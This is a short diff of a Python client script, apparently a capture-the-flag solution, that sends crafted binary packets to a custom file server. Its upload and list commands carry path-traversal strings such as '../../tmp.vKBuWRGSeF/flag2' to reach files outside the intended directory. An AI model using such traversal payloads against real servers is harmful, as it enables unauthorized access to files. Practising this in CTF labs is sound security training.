@@ -20,15 +20,15 @@ with socket.create_connection((HOST, PORT), timeout=3000.0) as s:
 
     rep = s.recv(4096)
     print("Réponse du serveur:", rep)
-
+    """
     # UPLOAD
     data = ".././. archive.zip"
     nb_octets = len(data.encode("utf-8"))
     payload = bytes([0x01,0x04,0x00])+nb_octets.to_bytes(1, "big")+data.encode("utf-8")
     s.sendall(payload)
-
+    """
     # LS
-    data = "../../tmp.vKBuWRGSeF/flag2"
+    data = ".././."
     nb_octets = len(data.encode("utf-8"))
     payload = bytes([0x01,0x02,0x00])+nb_octets.to_bytes(1, "big")+data.encode("utf-8")
     s.sendall(payload)
